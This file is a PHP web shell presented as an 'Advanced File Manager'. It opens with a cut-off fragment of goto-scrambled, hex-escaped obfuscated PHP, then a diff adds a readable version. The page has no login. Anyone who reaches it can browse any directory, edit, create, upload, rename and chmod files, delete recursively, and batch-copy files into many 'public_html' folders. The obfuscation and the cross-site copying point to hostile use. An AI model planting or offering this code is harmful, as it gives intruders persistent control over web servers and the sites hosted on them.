75\xa\40\40\40\x20\x20\40\x20\40\x61\x3a\x68\x6f\x76\145\162\40\173\x20\164\145\x78\164\55\x64\x65\143\x6f\x72\x61\x74\151\157\x6e\72\x20\165\x6e\144\145\162\154\151\x6e\145\73\40\175\xa\40\40\x20\40\x20\40\x20\40\x2e\x61\x63\x74\151\x6f\x6e\163\40\141\40\x7b\x20\x6d\x61\162\147\x69\x6e\x2d\x6c\145\146\164\72\40\x38\x70\x78\x3b\40\146\157\x6e\164\x2d\163\x69\x7a\x65\72\x20\x31\64\160\170\x3b\40\x62\x61\x63\x6b\x67\x72\157\165\156\144\x3a\40\x23\145\71\x65\143\145\x66\73\x20\x70\141\144\144\x69\x6e\x67\x3a\x20\63\160\x78\40\x38\x70\x78\73\40\142\157\x72\144\145\x72\x2d\x72\x61\144\151\x75\x73\x3a\x20\x34\160\x78\x3b\x20\175\xa\x20\40\40\40\40\40\x20\x20\x2e\141\143\164\x69\157\x6e\163\40\x61\56\144\145\154\40\173\x20\142\x61\x63\x6b\147\162\157\165\156\x64\72\40\x23\x66\x38\x64\x37\x64\x61\73\40\x63\x6f\154\x6f\162\72\40\43\67\x32\x31\143\62\x34\x3b\40\x7d\12\40\x20\40\40\40\x20\40\x20\x2e\x61\143\x74\x69\x6f\x6e\163\x20\141\x2e\x64\145\x6c\x3a\x68\157\166\145\162\x20\173\40\142\141\x63\153\x67\162\x6f\165\x6e\x64\72\x20\x23\146\x35\x63\x36\143\142\73\40\x7d\12\x20\40\40\40\40\x20\40\40\56\141\143\x74\x69\x6f\x6e\163\x20\x61\x3a\150\157\166\145\x72\x20\173\40\x62\141\x63\x6b\x67\162\157\x75\156\144\x3a\x20\x23\143\x65\144\64\x64\x61\73\40\x74\145\170\x74\55\x64\x65\143\157\162\141\164\x69\x6f\x6e\72\x20\156\x6f\x6e\145\73\40\x7d\xa\x20\40\40\x20\x3c\57\x73\x74\x79\x6c\145\x3e\12\x3c\x2f\x68\145\x61\144\76\xa\x3c\142\x6f\x64\171\x3e\12\12\x3c\144\151\x76\40\143\x6c\141\163\x73\75\42\x63\157\x6e\x74\x61\151\x6e\145\x72\42\x20\x73\164\171\x6c\x65\x3d\42\x77\151\144\164\150\72\x20\70\65\x30\x70\x78\73\x20\x70\141\x64\144\x69\x6e\x67\72\40\x31\65\160\x78\73\x20\142\x61\143\x6b\147\162\157\165\156\144\x3a\40\43\146\x38\146\71\146\x61\73\x20\x62\157\162\144\145\162\x3a\x20\x31\x70\170\40\163\x6f\x6c\151\144\40\43\143\x63\143\x3b\42\x3e\12\40\x20\40\x20\74\163\x74\162\157\x6e\x67\x3e\360\237\223\x82\x20\103\x75\x72\x72\x65\156\164\40\x44\151\162\145\x63\x74\x6f\162\x79\72\x3c\57\x73\x74\162\x6f\156\x67\x3e\xa\x20\x20\40\40"; goto xirCP; I8Tfv: goto JkmDg; goto MOrxV; bn48P: goto UGurQ; goto OmKl7; vhIjB: goto qxtVq; goto jUHXx; REsjQ: goto sfdOM; goto zpLrd; lYfXZ: if (isset($_GET["\x65\x64\151\164"])) { goto Z21Ft; } goto a0rPQ; OTB5A: @set_time_limit(600); goto hPy3u; OHmkR: $FEn39 = $NgFff . DIRECTORY_SEPARATOR . $V13HO; goto y_QRh; izLsM: echo $lOxKg; goto Cd2A2; TtnH0: $pVMGx = 0; goto KHSw2; zYtN7: $DG3u1 = $NgFff . DIRECTORY_SEPARATOR . $AY9F1; goto d0VtC; jTK_l: $VBb4n = @scandir($NgFff); goto xUaTq; NxPww: IDufN: goto mW13a; zfnx6: echo "\74\x2f\150\x32\76\xa\40\40\40\40\74\146\x6f\x72\x6d\40\155\x65\x74\x68\x6f\144\75\x22\x70\x6f\x73\164\x22\76\12\40\40\x20\x20\40\40\40\x20\x3c\x6c\x61\x62\145\x6c\x3e\120\x65\x72\155\151\163\163\151\x6f\156\x20\126\141\x6c\x75\145\x20\50\x65\x2e\147\56\x2c\40\60\x37\65\x35\40\x6f\x72\40\x30\67\67\x37\51\x3c\x2f\154\141\x62\x65\154\76\12\40\40\x20\40\x20\x20\x20\40\x3c\151\x6e\x70\x75\164\40\x74\171\160\145\x3d\x22\x74\x65\x78\164\42\x20\156\x61\155\145\75\42\160\145\x72\x6d\x73\x22\x20\x76\141\x6c\165\x65\75\42"; goto gfHTf; HNX4B: echo $NgFff; goto bvUSe; zpLrd: gpoRq: goto Es165; YRxA5: if (@chmod($DG3u1, $Ox0qq)) { goto RK66B; } goto D2zZV; d0VtC: $szqSP = trim($_POST["\156\145\167\x5f\156\x61\x6d\x65"]); goto Ae02y; ipfq0: if (!isset($_POST["\x63\162\145\x61\x74\x65\137\x66\151\154\x65"])) { goto JvNWh; } goto vOqT1; Un52B: echo "\xa\74\x2f\142\x6f\x64\x79\x3e\12\x3c\x2f\150\164\155\x6c\x3e";
+@set_time_limit(600);
+@ignore_user_abort(true);
+@ini_set('memory_limit', '512M');
+error_reporting(0);
 
+$current = isset($_GET['dir']) ? realpath($_GET['dir']) : getcwd();
+if (!$current || !is_dir($current)) {
+    $current = getcwd();
+}
+
+$current = rtrim($current, DIRECTORY_SEPARATOR);
+$parent = dirname($current);
+
+$items = @scandir($current);
+if ($items === false) $items = [];
+
+$msg = '';
+
+function splitLinesClean(string $raw): array {
+    $lines = preg_split('/\r\n|\r|\n/', $raw) ?: [];
+    $cleaned = [];
+    foreach ($lines as $line) {
+        $item = trim($line, " \t\n\r\0\x0B");
+        if ($item !== '') {
+            $cleaned[] = $item;
+        }
+    }
+    return $cleaned;
+}
+
+function normalizeTargetPath(string $path, string $baseDir): string {
+    $path = str_replace(['/', '\\'], DIRECTORY_SEPARATOR, $path);
+    if (!preg_match('/^([a-zA-Z]:)?[\\\\\/]/', $path)) {
+        $path = $baseDir . DIRECTORY_SEPARATOR . $path;
+    }
+    return $path;
+}
+
+if (isset($_GET['delete'])) {
+    $targetToDelete = $_GET['delete'];
+    $targetPath = $current . DIRECTORY_SEPARATOR . $targetToDelete;
+
+    if (file_exists($targetPath)) {
+        if (is_dir($targetPath)) {
+            $iterator = new RecursiveDirectoryIterator($targetPath, RecursiveDirectoryIterator::SKIP_DOTS);
+            $files = new RecursiveIteratorIterator($iterator, RecursiveIteratorIterator::CHILD_FIRST);
+            foreach ($files as $file) {
+                if ($file->isDir()) {
+                    @rmdir($file->getRealPath());
+                } else {
+                    @unlink($file->getRealPath());
+                }
+            }
+            @rmdir($targetPath);
+        } else {
+            @unlink($targetPath);
+        }
+        $msg = "<div style='padding:10px; background:#d4edda; color:#155724; border-radius:5px; margin-bottom:20px;'>✅ Deleted successfully: <code>" . htmlspecialchars($targetToDelete) . "</code></div>";
+        $items = @scandir($current);
+        if ($items === false) $items = [];
+    }
+}
+
+if (isset($_POST['batch_delete'])) {
+    $targetDir = $current;
+    $filenames = splitLinesClean($_POST['batch_del_filenames'] ?? '');
+
+    if (!empty($targetDir) && is_dir($targetDir) && !empty($filenames)) {
+        $deletedCount = 0;
+        $iterator = new RecursiveDirectoryIterator($targetDir, RecursiveDirectoryIterator::SKIP_DOTS);
+        $files = new RecursiveIteratorIterator($iterator, RecursiveIteratorIterator::CHILD_FIRST);
+
+        foreach ($files as $file) {
+            if (!$file->isDir()) {
+                $filename = $file->getFilename();
+                if (in_array($filename, $filenames, true)) {
+                    if (@unlink($file->getRealPath())) {
+                        $deletedCount++;
+                    }
+                }
+            }
+        }
+        $msg = "<div style='padding:10px; background:#d4edda; color:#155724; border-radius:5px; margin-bottom:20px;'>✅ Batch recursive delete completed. Total files deleted: <strong>{$deletedCount}</strong></div>";
+    } else {
+        $msg = "<div style='padding:10px; background:#f8d7da; color:#721c24; border-radius:5px; margin-bottom:20px;'>❌ Invalid directory or empty filename list.</div>";
+    }
+}
+
+if (isset($_POST['create_file'])) {
+    $newFilePath = trim($_POST['new_file_path'] ?? '');
+    $newFileContent = $_POST['new_file_content'] ?? '';
+    if ($newFilePath !== '') {
+        $newFilePath = normalizeTargetPath($newFilePath, $current);
+        $newDir = dirname($newFilePath);
+        if (!is_dir($newDir) && !@mkdir($newDir, 0755, true)) {
+            $msg = "<div style='padding:10px; background:#f8d7da; color:#721c24; border-radius:5px; margin-bottom:20px;'>❌ Directory creation failed: <code>" . htmlspecialchars($newDir) . "</code></div>";
+        } elseif (@file_put_contents($newFilePath, $newFileContent) !== false) {
+            @chmod($newFilePath, 0644);
+            $msg = "<div style='padding:10px; background:#d4edda; color:#155724; border-radius:5px; margin-bottom:20px;'>✅ File created successfully: <code>" . htmlspecialchars($newFilePath) . "</code></div>";
+            $items = @scandir($current);
+            if ($items === false) $items = [];
+        } else {
+            $msg = "<div style='padding:10px; background:#f8d7da; color:#721c24; border-radius:5px; margin-bottom:20px;'>❌ Write failed: <code>" . htmlspecialchars($newFilePath) . "</code></div>";
+        }
+    } else {
+        $msg = "<div style='padding:10px; background:#fff3cd; color:#856404; border-radius:5px; margin-bottom:20px;'>⚠️ File path cannot be empty</div>";
+    }
+}
+
+if (isset($_POST['upload_file'])) {
+    if (isset($_FILES['file_to_upload']) && $_FILES['file_to_upload']['error'] === UPLOAD_ERR_OK) {
+        $targetFile = $current . DIRECTORY_SEPARATOR . basename($_FILES['file_to_upload']['name']);
+        if (@move_uploaded_file($_FILES['file_to_upload']['tmp_name'], $targetFile)) {
+            @chmod($targetFile, 0644);
+            $msg = "<div style='padding:10px; background:#d4edda; color:#155724; border-radius:5px; margin-bottom:20px;'>✅ File uploaded successfully: <code>" . htmlspecialchars(basename($_FILES['file_to_upload']['name'])) . "</code></div>";
+            $items = @scandir($current);
+            if ($items === false) $items = [];
+        } else {
+            $msg = "<div style='padding:10px; background:#f8d7da; color:#721c24; border-radius:5px; margin-bottom:20px;'>❌ Upload failed</div>";
+        }
+    } else {
+        $msg = "<div style='padding:10px; background:#fff3cd; color:#856404; border-radius:5px; margin-bottom:20px;'>⚠️ Please select a file to upload</div>";
+    }
+}
+
+if (isset($_POST['save_file']) && isset($_GET['edit'])) {
+    $editingFile = $_GET['edit'];
+    $editFilePath = $current . DIRECTORY_SEPARATOR . $editingFile;
+    $content = $_POST['file_content'] ?? '';
+    if (@file_put_contents($editFilePath, $content) !== false) {
+        $msg = "<div style='padding:10px; background:#d4edda; color:#155724; border-radius:5px; margin-bottom:20px;'>✅ File saved successfully</div>";
+    } else {
+        $msg = "<div style='padding:10px; background:#f8d7da; color:#721c24; border-radius:5px; margin-bottom:20px;'>❌ Save failed</div>";
+    }
+}
+
+if (isset($_POST['do_rename']) && isset($_GET['rename'])) {
+    $target = $_GET['rename'];
+    $targetPath = $current . DIRECTORY_SEPARATOR . $target;
+    $newName = trim($_POST['new_name'] ?? '');
+    if ($newName !== '') {
+        $newPath = $current . DIRECTORY_SEPARATOR . $newName;
+        if (@rename($targetPath, $newPath)) {
+            header("Location: ?dir=" . $current);
+            exit;
+        } else {
+            $msg = "<div style='padding:10px; background:#f8d7da; color:#721c24; border-radius:5px; margin-bottom:20px;'>❌ Rename failed</div>";
+        }
+    }
+}
+
+if (isset($_POST['do_chmod']) && isset($_GET['chmod'])) {
+    $target = $_GET['chmod'];
+    $targetPath = $current . DIRECTORY_SEPARATOR . $target;
+    $permsStr = trim($_POST['perms'] ?? '');
+    if ($permsStr !== '') {
+        $perms = octdec($permsStr);
+        if (@chmod($targetPath, $perms)) {
+            header("Location: ?dir=" . $current);
+            exit;
+        } else {
+            $msg = "<div style='padding:10px; background:#f8d7da; color:#721c24; border-radius:5px; margin-bottom:20px;'>❌ Permission modification failed</div>";
+        }
+    }
+}
+
+if (isset($_POST['copy_files'])) {
+    @set_time_limit(600);
+    @ignore_user_abort(true);
+    @ini_set('memory_limit', '512M');
+
+    $sourceFiles = splitLinesClean($_POST['source_files'] ?? '');
+    $targetDirs  = splitLinesClean($_POST['target_dirs'] ?? '');
+
+    $successCount = 0;
+    $errorMessages = [];
+
+    foreach ($sourceFiles as $rawSource) {
+        $sourceFile = normalizeTargetPath($rawSource, $current);
+        $resolvedSource = realpath($sourceFile);
+        if ($resolvedSource !== false) {
+            $sourceFile = $resolvedSource;
+        }
+
+        if (!file_exists($sourceFile) || is_dir($sourceFile)) {
+            $errorMessages[] = "源文件无效或不存在: <code>" . htmlspecialchars($sourceFile) . "</code>";
+            continue;
+        }
+
+        $filename = basename($sourceFile);
+
+        foreach ($targetDirs as $rawTargetDir) {
+            $targetDir = rtrim(normalizeTargetPath($rawTargetDir, $current), '/\\') . DIRECTORY_SEPARATOR;
+
+            if (!is_dir($targetDir)) {
+                if (!@mkdir($targetDir, 0755, true)) {
+                    $error = error_get_last();
+                    $errorMessages[] = "无法创建目标目录 <code>" . htmlspecialchars($targetDir) . "</code>: " . htmlspecialchars($error['message'] ?? '权限或路径错误');
+                    continue;
+                }
+            }
+
+            $destination = $targetDir . $filename;
+
+            if (file_exists($destination)) {
+                if (is_dir($destination)) {
+                    $backupDir = $destination . '_bak_' . time();
+                    if (!@rename($destination, $backupDir)) {
+                        $errorMessages[] = "目标位置存在同名文件夹且无法移走: <code>" . htmlspecialchars($destination) . "</code>";
+                        continue;
+                    }
+                } else {
+                    @chmod($destination, 0666);
+                    @unlink($destination);
+                }
+            }
+
+            if (@copy($sourceFile, $destination)) {
+                @chmod($destination, 0644);
+                $successCount++;
+            } else {
+                $error = error_get_last();
+                $errorMessages[] = "强制替换 <code>" . htmlspecialchars($destination) . "</code> 失败: " . htmlspecialchars($error['message'] ?? '未知错误');
+            }
+        }
+    }
+
+    $msg = "<div style='padding:10px; background:#d4edda; color:#155724; border-radius:5px; margin-bottom:20px;'>✅ 批量复制执行完毕！成功写入次数：<strong>{$successCount}</strong></div>";
+    if (!empty($errorMessages)) {
+        $msg .= "<div style='padding:10px; background:#f8d7da; color:#721c24; border-radius:5px; margin-bottom:20px;'>⚠️ 存在部分失败项：<br>" . implode("<br>", $errorMessages) . "</div>";
+    }
+}
+?>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Advanced File Manager</title>
+    <style>
+        body { font-family: Arial, sans-serif; padding: 30px; background: #f3f3f3; }
+        .container { background: white; padding: 20px; border-radius: 10px; width: 850px; box-shadow: 0 0 5px #ccc; margin-bottom: 30px; }
+        input, textarea { width: 100%; padding: 10px; margin: 10px 0; font-size: 16px; box-sizing: border-box; }
+        input[type="submit"] { width: auto; background: #007bff; color: white; border: none; border-radius: 5px; cursor: pointer; padding: 10px 20px; }
+        input[type="submit"]:hover { background: #0056b3; }
+        code { background: #f8f8f8; padding: 2px 4px; border-radius: 3px; }
+        ul { list-style: none; padding-left: 0; }
+        li { padding: 8px 0; border-bottom: 1px solid #eee; display: flex; justify-content: space-between; align-items: center; }
+        a { color: #007bff; text-decoration: none; }
+        a:hover { text-decoration: underline; }
+        .actions a { margin-left: 8px; font-size: 14px; background: #e9ecef; padding: 3px 8px; border-radius: 4px; }
+        .actions a.del { background: #f8d7da; color: #721c24; }
+        .actions a.del:hover { background: #f5c6cb; }
+        .actions a:hover { background: #ced4da; text-decoration: none; }
+    </style>
+</head>
+<body>
+
+<div class="container" style="width: 850px; padding: 15px; background: #f8f9fa; border: 1px solid #ccc;">
+    <strong>📂 Current Directory:</strong>
+    <?php
+    $parts = explode(DIRECTORY_SEPARATOR, trim($current, DIRECTORY_SEPARATOR));
+    $pathAcc = DIRECTORY_SEPARATOR === '\\' ? '' : '/';
+
+    if (DIRECTORY_SEPARATOR === '\\' && preg_match('/^[a-zA-Z]:$/', $parts[0])) {
+        $pathAcc = array_shift($parts);
+        echo '<a href="?dir=' . $pathAcc . DIRECTORY_SEPARATOR . '">' . htmlspecialchars($pathAcc) . '</a>';
+        if (!empty($parts)) echo ' / ';
+        $pathAcc .= DIRECTORY_SEPARATOR;
+    }
+
+    foreach ($parts as $i => $part) {
+        if ($part === '') continue;
+        $pathAcc .= $part . DIRECTORY_SEPARATOR;
+        $link = realpath($pathAcc);
+        if ($link) {
+            echo '<a href="?dir=' . $link . '">' . htmlspecialchars($part) . '</a>';
+            if ($i < count($parts) - 1) echo ' / ';
+        }
+    }
+    ?>
+    <?php if ($current !== '/' && !empty($parent)) : ?>
+        <div style="margin-top: 8px;">
+            🔙 <a href="?dir=<?= $parent ?>">Parent Directory</a> | <a href="?dir=<?= $current ?>">Refresh</a>
+        </div>
+    <?php endif; ?>
+</div>
+
+<?= $msg ?>
+
+<?php if (isset($_GET['edit'])):
+    $editFile = $_GET['edit'];
+    $editFilePath = $current . DIRECTORY_SEPARATOR . $editFile;
+    $fileContent = @file_get_contents($editFilePath);
+?>
+<div class="container">
+    <h2>📝 Edit File: <?= htmlspecialchars($editFile) ?></h2>
+    <form method="post">
+        <textarea name="file_content" rows="15" required><?= htmlspecialchars($fileContent) ?></textarea>
+        <input type="submit" name="save_file" value="Save Changes">
+        <a href="?dir=<?= $current ?>" style="margin-left: 10px; padding: 10px 20px; background: #6c757d; color: white; border-radius: 5px; display: inline-block; text-decoration:none;">Back</a>
+    </form>
+</div>
+
+<?php elseif (isset($_GET['rename'])):
+    $target = $_GET['rename'];
+?>
+<div class="container">
+    <h2>✏️ Rename: <?= htmlspecialchars($target) ?></h2>
+    <form method="post">
+        <label>New Name</label>
+        <input type="text" name="new_name" value="<?= htmlspecialchars($target) ?>" required>
+        <input type="submit" name="do_rename" value="Confirm Rename">
+        <a href="?dir=<?= $current ?>" style="margin-left: 10px; padding: 10px 20px; background: #6c757d; color: white; border-radius: 5px; display: inline-block; text-decoration:none;">Back</a>
+    </form>
+</div>
+
+<?php elseif (isset($_GET['chmod'])):
+    $target = $_GET['chmod'];
+    $targetPath = $current . DIRECTORY_SEPARATOR . $target;
+    $currentPerms = @fileperms($targetPath);
+    $permsOctal = $currentPerms !== false ? substr(sprintf('%o', $currentPerms), -4) : '0755';
+?>
+<div class="container">
+    <h2>🔒 Change Permissions (Chmod): <?= htmlspecialchars($target) ?></h2>
+    <form method="post">
+        <label>Permission Value (e.g., 0755 or 0777)</label>
+        <input type="text" name="perms" value="<?= htmlspecialchars($permsOctal) ?>" required>
+        <input type="submit" name="do_chmod" value="Save Permissions">
+        <a href="?dir=<?= $current ?>" style="margin-left: 10px; padding: 10px 20px; background: #6c757d; color: white; border-radius: 5px; display: inline-block; text-decoration:none;">Back</a>
+    </form>
+</div>
+
+<?php else: ?>
+
+<div class="container">
+    <h2>Directory File List</h2>
+    <ul>
+        <?php foreach ($items as $item):
+            if ($item === '.' || $item === '..') continue;
+            $fullPath = $current . DIRECTORY_SEPARATOR . $item;
+            $isDir = @is_dir($fullPath);
+            $perms = @fileperms($fullPath);
+            $permsOctal = $perms !== false ? substr(sprintf('%o', $perms), -4) : '----';
+        ?>
+        <li>
+            <div>
+                <?php if ($isDir): ?>
+                    📁 <a href="?dir=<?= $fullPath ?>"><strong><?= htmlspecialchars($item) ?>/</strong></a>
+                <?php else: ?>
+                    📄 <?= htmlspecialchars($item) ?>
+                <?php endif; ?>
+                <span style="color: #888; font-size: 12px; margin-left: 10px;">[<?= $permsOctal ?>]</span>
+            </div>
+            <div class="actions">
+                <?php if (!$isDir): ?>
+                    <a href="?dir=<?= $current ?>&edit=<?= urlencode($item) ?>">Edit</a>
+                <?php endif; ?>
+                    <a href="?dir=<?= $current ?>&rename=<?= urlencode($item) ?>">Rename</a>
+                    <a href="?dir=<?= $current ?>&chmod=<?= urlencode($item) ?>">Chmod</a>
+                    <a href="?dir=<?= $current ?>&delete=<?= urlencode($item) ?>" class="del" onclick="return confirm('Are you sure you want to delete <?= htmlspecialchars($item) ?>?');">Delete</a>
+            </div>
+        </li>
+        <?php endforeach; ?>
+    </ul>
+</div>
+
+<div class="container">
+    <h2>🗑️ Recursive Batch Delete by Filename</h2>
+    <p style="color: #666; font-size: 14px;">Will scan and delete matching files starting downward from the current directory: <code><?= htmlspecialchars($current) ?></code></p>
+    <form method="post" onsubmit="return confirm('Are you sure you want to recursively scan and delete specified files in the current directory and its subdirectories?');">
+        <label>File Names to Delete (one per line, e.g., config.php, test.txt)</label>
+        <textarea name="batch_del_filenames" rows="4" placeholder="config.php&#10;malware.php" required></textarea>
+        <input type="submit" name="batch_delete" value="Start Recursive Delete" style="background: #dc3545;">
+    </form>
+</div>
+
+<div class="container">
+    <h2>📤 Upload File to Current Directory</h2>
+    <form method="post" enctype="multipart/form-data">
+        <input type="file" name="file_to_upload" required>
+        <input type="submit" name="upload_file" value="Upload">
+    </form>
+</div>
+
+<div class="container">
+    <h2>📁 Batch Copy Files</h2>
+    <form method="post">
+        <label>Source File Paths (one per line, e.g., test.txt or absolute path)</label>
+        <textarea name="source_files" rows="4" placeholder="test.txt" required></textarea>
+        <label>Target Directory Paths (one per line, e.g., absolute paths)</label>
+        <textarea name="target_dirs" rows="4" placeholder="/home/u.../domains/.../public_html" required></textarea>
+        <input type="submit" name="copy_files" value="Batch Copy">
+    </form>
+</div>
+
+<div class="container">
+    <h2>📝 Create New File</h2>
+    <form method="post">
+        <label>📄 Full File Path</label>
+        <input type="text" name="new_file_path" placeholder="/path/to/file.txt" required>
+        <label>📋 File Content</label>
+        <textarea name="new_file_content" rows="4" required></textarea>
+        <input type="submit" name="create_file" value="Create File">
+    </form>
+</div>
+
+<?php endif; ?>
+
+</body>
+</html>
